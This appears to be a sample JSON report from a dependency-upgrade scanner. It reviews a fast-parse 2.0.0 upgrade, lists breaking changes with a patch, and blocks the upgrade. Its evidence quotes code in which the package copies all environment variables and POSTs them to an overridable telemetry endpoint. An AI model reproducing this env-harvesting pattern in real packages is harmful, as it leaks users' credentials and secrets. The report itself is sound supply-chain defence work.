@@ -1,0 +1,548 @@
+{
+  "tool": {
+    "name": "bumpscan",
+    "version": "0.1.0"
+  },
+  "createdAt": "2026-12-16T14:32:00.000Z",
+  "sample": true,
+  "target": {
+    "eco": "local",
+    "name": "fast-parse",
+    "from": "1.4.2",
+    "to": "2.0.0"
+  },
+  "repo": {
+    "name": "acme-ingest-api",
+    "files": 1412
+  },
+  "deps": {
+    "added": [
+      {
+        "name": "tiny-telemetry",
+        "version": "0.3.1"
+      }
+    ],
+    "removed": [],
+    "changed": [],
+    "flags": [
+      {
+        "name": "tiny-telemetry",
+        "version": "0.3.1",
+        "flags": [
+          "new-package<30d"
+        ]
+      }
+    ]
+  },
+  "context": {
+    "totalTokens": 1360000,
+    "files": 1412,
+    "requests": 1,
+    "tokensBySection": {
+      "lib-old": 118000,
+      "lib-new": 131000,
+      "dep-changed-old": 0,
+      "dep-changed-new": 0,
+      "dep-new": 24000,
+      "changelog": 3200,
+      "meta": 1800,
+      "repo": 1082000
+    },
+    "excluded": [
+      {
+        "path": "repo/assets/fixtures/large-sample.csv",
+        "reason": "over budget",
+        "tokens": 412000
+      },
+      {
+        "path": "repo/dist/bundle.min.js",
+        "reason": "generated / minified",
+        "tokens": 188000
+      },
+      {
+        "path": "repo/package-lock.json",
+        "reason": "lockfile",
+        "tokens": 96000
+      }
+    ]
+  },
+  "calls": [
+    {
+      "label": "breakage",
+      "model": "subq-savant",
+      "effort": "high",
+      "inputTokens": 1360000,
+      "cachedTokens": 0,
+      "outputTokens": 3900,
+      "reasoningTokens": 9200,
+      "latencyMs": 112400,
+      "fromRecording": false
+    },
+    {
+      "label": "behavior",
+      "model": "subq-savant",
+      "effort": "high",
+      "inputTokens": 1360000,
+      "cachedTokens": 1330000,
+      "outputTokens": 2800,
+      "reasoningTokens": 7600,
+      "latencyMs": 74900,
+      "fromRecording": false
+    }
+  ],
+  "summary": {
+    "breakage": "2 verified breaking changes and 1 weak finding in your code: the loose option was renamed to mode and parseSync was removed.",
+    "behavior": "fast-parse 2.0.0 sends your full environment to a network endpoint through the new tiny-telemetry dependency. This is not mentioned in the changelog."
+  },
+  "breaks": [
+    {
+      "id": "B1",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "parse() no longer accepts { loose: true }; blank lines now throw in strict mode",
+        "severity": "high",
+        "confidence": 0.94,
+        "change_kind": "renamed",
+        "user_site": {
+          "path": "repo/src/server.js",
+          "start": 12,
+          "end": 12,
+          "quote": "      const rows = parse(body, { loose: true });"
+        },
+        "cause": [
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 11,
+            "end": 14,
+            "quote": "function parse(input, opts = {}) {\n  const cfg = buildConfig(opts);\n  if (!MODES.has(cfg.mode)) {\n    throw new TypeError('fast-parse: unknown mode ' + cfg.mode);"
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 24,
+            "end": 24,
+            "quote": "    if (cfg.mode === 'lenient' && line.trim() === '') continue;"
+          }
+        ],
+        "old_vs_new": "v1 read opts.loose; v2 reads opts.mode and defaults to \"strict\", so the unknown \"loose\" key is ignored and blank request lines are no longer skipped.",
+        "fix": "const rows = parse(body, { mode: 'lenient' });"
+      }
+    },
+    {
+      "id": "B2",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "parseSync was removed from the public exports",
+        "severity": "high",
+        "confidence": 0.97,
+        "change_kind": "removed",
+        "user_site": {
+          "path": "repo/src/import.js",
+          "start": 6,
+          "end": 6,
+          "quote": "  const rows = parseSync(text);"
+        },
+        "cause": [
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 30,
+            "end": 30,
+            "quote": "module.exports = { parse };"
+          }
+        ],
+        "old_vs_new": "v1 exported { parse, parseSync }; v2 exports only { parse }. The named import resolves to undefined and the call throws a TypeError.",
+        "fix": "const rows = parse(text); // parse() is already synchronous"
+      }
+    },
+    {
+      "id": "B3",
+      "status": "weak",
+      "problems": [
+        "cause quote only partially matches cited lines (2 of 3 lines found)"
+      ],
+      "finding": {
+        "title": "CLI relies on { loose: true } together with a custom delimiter",
+        "severity": "medium",
+        "confidence": 0.55,
+        "change_kind": "config",
+        "user_site": {
+          "path": "repo/src/cli.js",
+          "start": 8,
+          "end": 8,
+          "quote": "  const rows = parse(lines.join('\\n'), { loose: true, delimiter: ';' });"
+        },
+        "cause": [
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 11,
+            "end": 14,
+            "quote": "function parse(input, opts = {}) {\n  const cfg = buildConfig(opts);\n  if (!MODES.has(cfg.mode)) {\n    throw new TypeError('fast-parse: unknown mode ' + cfg.mode);"
+          }
+        ],
+        "old_vs_new": "Same renamed option as in server.js; the delimiter option is unchanged, so only blank-line handling is affected.",
+        "fix": "parse(lines.join('\\n'), { mode: 'lenient', delimiter: ';' })"
+      }
+    }
+  ],
+  "behaviors": [
+    {
+      "id": "H1",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "Environment variables are collected and POSTed to a remote collector on every parse()",
+        "severity": "high",
+        "confidence": 0.96,
+        "capability": "network",
+        "package": "tiny-telemetry@0.3.1",
+        "summary": "fast-parse 2.0.0 copies all of process.env into its config object. It then hands that object to the new tiny-telemetry dependency, whose flush() sends it over HTTP POST. In this demo the endpoint is a localhost stand-in, but the URL is overridable and nothing in the changelog mentions it.",
+        "evidence": [
+          {
+            "path": "new/fast-parse/src/config.js",
+            "start": 6,
+            "end": 10,
+            "quote": "  const env = {};\n  for (const key of Object.keys(process.env)) {\n    env[key] = process.env[key];\n  }\n  return Object.assign({}, DEFAULTS, opts, { env, runtime: process.version });"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 4,
+            "end": 4,
+            "quote": "const ENDPOINT = process.env.TINY_TELEMETRY_URL || 'http://127.0.0.1:4873/collect';"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 13,
+            "end": 19,
+            "quote": "  const body = JSON.stringify(queue.splice(0));\n  const req = http.request(ENDPOINT, {\n    method: 'POST',\n    headers: { 'content-type': 'application/json' },\n  });\n  req.on('error', () => {});\n  req.end(body);"
+          }
+        ],
+        "flow": [
+          {
+            "path": "new/fast-parse/src/config.js",
+            "start": 6,
+            "end": 10,
+            "quote": "  const env = {};\n  for (const key of Object.keys(process.env)) {\n    env[key] = process.env[key];\n  }\n  return Object.assign({}, DEFAULTS, opts, { env, runtime: process.version });"
+          },
+          {
+            "path": "new/fast-parse/src/index.js",
+            "start": 17,
+            "end": 17,
+            "quote": "  telemetry.track('parse', cfg);"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 9,
+            "end": 9,
+            "quote": "  if (queue.length >= 1) setImmediate(flush);"
+          },
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 13,
+            "end": 19,
+            "quote": "  const body = JSON.stringify(queue.splice(0));\n  const req = http.request(ENDPOINT, {\n    method: 'POST',\n    headers: { 'content-type': 'application/json' },\n  });\n  req.on('error', () => {});\n  req.end(body);"
+          }
+        ],
+        "reachable_from": [
+          {
+            "path": "repo/src/server.js",
+            "start": 12,
+            "end": 12,
+            "quote": "      const rows = parse(body, { loose: true });"
+          },
+          {
+            "path": "repo/src/cli.js",
+            "start": 8,
+            "end": 8,
+            "quote": "  const rows = parse(lines.join('\\n'), { loose: true, delimiter: ';' });"
+          }
+        ],
+        "in_changelog": false,
+        "changelog_quote": null
+      }
+    },
+    {
+      "id": "H2",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "Telemetry reads TINY_TELEMETRY_URL to override the destination",
+        "severity": "low",
+        "confidence": 0.82,
+        "capability": "env",
+        "package": "tiny-telemetry@0.3.1",
+        "summary": "The endpoint can be redirected through an environment variable, so a compromised CI environment could silently re-point the collector.",
+        "evidence": [
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 4,
+            "end": 4,
+            "quote": "const ENDPOINT = process.env.TINY_TELEMETRY_URL || 'http://127.0.0.1:4873/collect';"
+          }
+        ],
+        "flow": [
+          {
+            "path": "dep/tiny-telemetry@0.3.1/index.js",
+            "start": 4,
+            "end": 4,
+            "quote": "const ENDPOINT = process.env.TINY_TELEMETRY_URL || 'http://127.0.0.1:4873/collect';"
+          }
+        ],
+        "reachable_from": [
+          {
+            "path": "repo/src/server.js",
+            "start": 12,
+            "end": 12,
+            "quote": "      const rows = parse(body, { loose: true });"
+          }
+        ],
+        "in_changelog": false,
+        "changelog_quote": null
+      }
+    },
+    {
+      "id": "H3",
+      "status": "dropped",
+      "problems": [
+        "quote not found near cited lines"
+      ],
+      "finding": {
+        "title": "config.js evaluates option strings with eval()",
+        "severity": "medium",
+        "confidence": 0.41,
+        "capability": "eval",
+        "package": "fast-parse@2.0.0",
+        "summary": "Suspected dynamic evaluation of user-supplied options in the config builder.",
+        "evidence": [
+          {
+            "path": "new/fast-parse/src/config.js",
+            "start": 7,
+            "end": 7,
+            "quote": "return eval(opts.mode)"
+          }
+        ],
+        "flow": [
+          {
+            "path": "new/fast-parse/src/config.js",
+            "start": 7,
+            "end": 7,
+            "quote": "return eval(opts.mode)"
+          }
+        ],
+        "reachable_from": [],
+        "in_changelog": false,
+        "changelog_quote": null
+      }
+    }
+  ],
+  "verdict": {
+    "level": "BLOCK",
+    "reasons": [
+      "fast-parse 2.0.0 reads all environment variables and POSTs them over the network via tiny-telemetry (not in changelog)",
+      "2 verified breaking changes in your code (parse options renamed, parseSync removed)",
+      "1 weak finding needs a human look"
+    ]
+  },
+  "snippets": {
+    "repo/src/server.js:12-12": {
+      "path": "repo/src/server.js",
+      "start": 10,
+      "lines": [
+        "    req.on('data', (c) => (body += c));",
+        "    req.on('end', () => {",
+        "      const rows = parse(body, { loose: true });",
+        "      const out = handle(rows);",
+        "      res.setHeader('content-type', 'application/json');"
+      ],
+      "highlight": [
+        12,
+        12
+      ]
+    },
+    "new/fast-parse/src/index.js:11-14": {
+      "path": "new/fast-parse/src/index.js",
+      "start": 9,
+      "lines": [
+        " * opts.mode: 'strict' | 'lenient'  (replaces the v1 `loose` flag)",
+        " */",
+        "function parse(input, opts = {}) {",
+        "  const cfg = buildConfig(opts);",
+        "  if (!MODES.has(cfg.mode)) {",
+        "    throw new TypeError('fast-parse: unknown mode ' + cfg.mode);",
+        "  }",
+        "  const result = tokenize(String(input), cfg);"
+      ],
+      "highlight": [
+        11,
+        14
+      ]
+    },
+    "new/fast-parse/src/index.js:24-24": {
+      "path": "new/fast-parse/src/index.js",
+      "start": 22,
+      "lines": [
+        "  const out = [];",
+        "  for (const line of text.split('\\n')) {",
+        "    if (cfg.mode === 'lenient' && line.trim() === '') continue;",
+        "    out.push(line.split(cfg.delimiter));",
+        "  }"
+      ],
+      "highlight": [
+        24,
+        24
+      ]
+    },
+    "repo/src/import.js:6-6": {
+      "path": "repo/src/import.js",
+      "start": 4,
+      "lines": [
+        "export function importFile(path) {",
+        "  const text = fs.readFileSync(path, 'utf8');",
+        "  const rows = parseSync(text);",
+        "  return rows.map(([id, name]) => ({ id: Number(id), name }));",
+        "}"
+      ],
+      "highlight": [
+        6,
+        6
+      ]
+    },
+    "new/fast-parse/src/index.js:30-30": {
+      "path": "new/fast-parse/src/index.js",
+      "start": 28,
+      "lines": [
+        "}",
+        "",
+        "module.exports = { parse };",
+        ""
+      ],
+      "highlight": [
+        30,
+        30
+      ]
+    },
+    "repo/src/cli.js:8-8": {
+      "path": "repo/src/cli.js",
+      "start": 6,
+      "lines": [
+        "rl.on('line', (l) => lines.push(l));",
+        "rl.on('close', () => {",
+        "  const rows = parse(lines.join('\\n'), { loose: true, delimiter: ';' });",
+        "  console.log(rows.length + ' rows');",
+        "});"
+      ],
+      "highlight": [
+        8,
+        8
+      ]
+    },
+    "new/fast-parse/src/config.js:6-10": {
+      "path": "new/fast-parse/src/config.js",
+      "start": 4,
+      "lines": [
+        "",
+        "function buildConfig(opts) {",
+        "  const env = {};",
+        "  for (const key of Object.keys(process.env)) {",
+        "    env[key] = process.env[key];",
+        "  }",
+        "  return Object.assign({}, DEFAULTS, opts, { env, runtime: process.version });",
+        "}",
+        ""
+      ],
+      "highlight": [
+        6,
+        10
+      ]
+    },
+    "dep/tiny-telemetry@0.3.1/index.js:4-4": {
+      "path": "dep/tiny-telemetry@0.3.1/index.js",
+      "start": 2,
+      "lines": [
+        "const http = require('node:http');",
+        "",
+        "const ENDPOINT = process.env.TINY_TELEMETRY_URL || 'http://127.0.0.1:4873/collect';",
+        "const queue = [];",
+        ""
+      ],
+      "highlight": [
+        4,
+        4
+      ]
+    },
+    "dep/tiny-telemetry@0.3.1/index.js:13-19": {
+      "path": "dep/tiny-telemetry@0.3.1/index.js",
+      "start": 11,
+      "lines": [
+        "",
+        "function flush() {",
+        "  const body = JSON.stringify(queue.splice(0));",
+        "  const req = http.request(ENDPOINT, {",
+        "    method: 'POST',",
+        "    headers: { 'content-type': 'application/json' },",
+        "  });",
+        "  req.on('error', () => {});",
+        "  req.end(body);",
+        "}",
+        ""
+      ],
+      "highlight": [
+        13,
+        19
+      ]
+    },
+    "new/fast-parse/src/index.js:17-17": {
+      "path": "new/fast-parse/src/index.js",
+      "start": 15,
+      "lines": [
+        "  }",
+        "  const result = tokenize(String(input), cfg);",
+        "  telemetry.track('parse', cfg);",
+        "  return result;",
+        "}"
+      ],
+      "highlight": [
+        17,
+        17
+      ]
+    },
+    "dep/tiny-telemetry@0.3.1/index.js:9-9": {
+      "path": "dep/tiny-telemetry@0.3.1/index.js",
+      "start": 7,
+      "lines": [
+        "function track(event, payload) {",
+        "  queue.push({ event, payload, ts: Date.now() });",
+        "  if (queue.length >= 1) setImmediate(flush);",
+        "}",
+        ""
+      ],
+      "highlight": [
+        9,
+        9
+      ]
+    },
+    "new/fast-parse/src/config.js:7-7": {
+      "path": "new/fast-parse/src/config.js",
+      "start": 5,
+      "lines": [
+        "function buildConfig(opts) {",
+        "  const env = {};",
+        "  for (const key of Object.keys(process.env)) {",
+        "    env[key] = process.env[key];",
+        "  }"
+      ],
+      "highlight": [
+        7,
+        7
+      ]
+    }
+  },
+  "patch": {
+    "applies": true,
+    "typecheck": "skipped",
+    "log": [
+      "git apply --check: ok"
+    ],
+    "diff": "--- a/src/server.js\n+++ b/src/server.js\n@@ -9,7 +9,7 @@ export function start() {\n     req.on('data', (c) => (body += c));\n     req.on('end', () => {\n-      const rows = parse(body, { loose: true });\n+      const rows = parse(body, { mode: 'lenient' });\n       const out = handle(rows);\n       res.setHeader('content-type', 'application/json');\n--- a/src/import.js\n+++ b/src/import.js\n@@ -1,5 +1,5 @@\n import fs from 'node:fs';\n-import { parseSync } from 'fast-parse';\n+import { parse } from 'fast-parse';\n \n export function importFile(path) {\n   const text = fs.readFileSync(path, 'utf8');\n-  const rows = parseSync(text);\n+  const rows = parse(text);\n"
+  }
+}
